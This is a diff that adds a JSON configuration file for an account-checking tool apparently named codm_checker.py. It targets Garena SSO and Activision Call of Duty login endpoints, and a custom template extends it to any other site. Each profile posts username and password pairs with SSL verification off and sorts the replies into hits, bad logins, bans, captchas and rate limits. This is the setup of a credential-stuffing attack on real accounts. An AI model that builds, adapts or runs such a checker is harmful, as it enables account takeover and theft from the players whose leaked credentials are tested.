@@ -1,0 +1,91 @@
+{
+  "default_profile": "garena",
+  "notes": [
+    "Garena rotates its SSO endpoints/params from time to time. If results look wrong, run:",
+    "  python codm_checker.py --profile garena --probe gooduser:goodpass baduser:badpass",
+    "then fix 'url'/'params'/'form' and the 'rules' in this file to match what you see.",
+    "Rules are checked in ascending 'priority' order; first match wins.",
+    "Rule match types: regex (on body text), json_key (+ optional json_equals), cookie, http."
+  ],
+  "profiles": {
+    "garena": {
+      "description": "Garena SSO login (PH/SEA CODM accounts live here)",
+      "method": "POST",
+      "url": "https://sso.garena.com/api/login",
+      "params": {
+        "app_id": "10005",
+        "format": "json"
+      },
+      "form": {
+        "login_id": "{user}",
+        "password": "{pass}"
+      },
+      "form_encoding": "form",
+      "allow_redirects": true,
+      "verify_ssl": false,
+      "headers": {
+        "Accept": "application/json, text/plain, */*",
+        "Origin": "https://sso.garena.com",
+        "Referer": "https://sso.garena.com/universal/login?app_id=10005"
+      },
+      "rules": [
+        {"status": "CAPTCHA", "priority": 5, "regex": "captcha|recaptcha|hcaptcha|verify you are human|challenge_required", "note": "captcha gate"},
+        {"status": "RATELIMIT", "priority": 6, "regex": "rate.?limit|too many (requests|attempts)|try again later|slow down", "note": "rate limited"},
+        {"status": "BANNED", "priority": 8, "regex": "banned|suspended|permanently blocked|account (is )?locked|disabled", "note": "banned/locked"},
+        {"status": "HIT", "priority": 10, "json_key": "data.uid", "note": "uid returned"},
+        {"status": "HIT", "priority": 11, "json_key": "uid", "note": "uid returned"},
+        {"status": "HIT", "priority": 12, "json_key": "data.session_key", "note": "session returned"},
+        {"status": "HIT", "priority": 13, "json_key": "session_key", "note": "session returned"},
+        {"status": "HIT", "priority": 14, "json_key": "data.access_token", "note": "token returned"},
+        {"status": "BAD", "priority": 20, "regex": "incorrect|wrong password|invalid (password|account|credentials)|account (does not exist|not found)|no such user|login failed|error_password", "note": "wrong password"},
+        {"status": "BAD", "priority": 25, "json_key": "error", "note": "error field present"},
+        {"status": "BAD", "priority": 26, "json_key": "data.error", "note": "error field present"}
+      ]
+    },
+    "activision": {
+      "description": "Activision web login (global CODM accounts)",
+      "method": "POST",
+      "url": "https://profile.callofduty.com/cod/login",
+      "form": {
+        "username": "{user}",
+        "password": "{pass}",
+        "remember_me": "true"
+      },
+      "form_encoding": "form",
+      "allow_redirects": true,
+      "verify_ssl": false,
+      "headers": {
+        "Accept": "text/html,application/xhtml+xml",
+        "Origin": "https://profile.callofduty.com",
+        "Referer": "https://profile.callofduty.com/cod/login"
+      },
+      "rules": [
+        {"status": "CAPTCHA", "priority": 5, "regex": "captcha|recaptcha|hcaptcha|verify you are human", "note": "captcha gate"},
+        {"status": "RATELIMIT", "priority": 6, "regex": "too many (requests|attempts)|rate.?limit|try again later", "note": "rate limited"},
+        {"status": "BANNED", "priority": 8, "regex": "banned|suspended|account (has been )?locked", "note": "banned/locked"},
+        {"status": "HIT", "priority": 10, "cookie": "ACT_SSO_COOKIE", "note": "sso cookie set"},
+        {"status": "HIT", "priority": 11, "regex": "logout|my account|sign out", "note": "logged-in page"},
+        {"status": "BAD", "priority": 20, "regex": "incorrect|invalid (password|email|credentials)|wrong password|login failed", "note": "wrong password"}
+      ]
+    },
+    "custom": {
+      "description": "Template - point this at any other login endpoint",
+      "method": "POST",
+      "url": "https://example.com/api/login",
+      "params": {},
+      "form": {
+        "username": "{user}",
+        "password": "{pass}"
+      },
+      "form_encoding": "form",
+      "allow_redirects": true,
+      "verify_ssl": false,
+      "headers": {},
+      "rules": [
+        {"status": "CAPTCHA", "priority": 5, "regex": "captcha"},
+        {"status": "HIT", "priority": 10, "json_key": "token"},
+        {"status": "BAD", "priority": 20, "regex": "incorrect|invalid|wrong"}
+      ]
+    }
+  }
+}
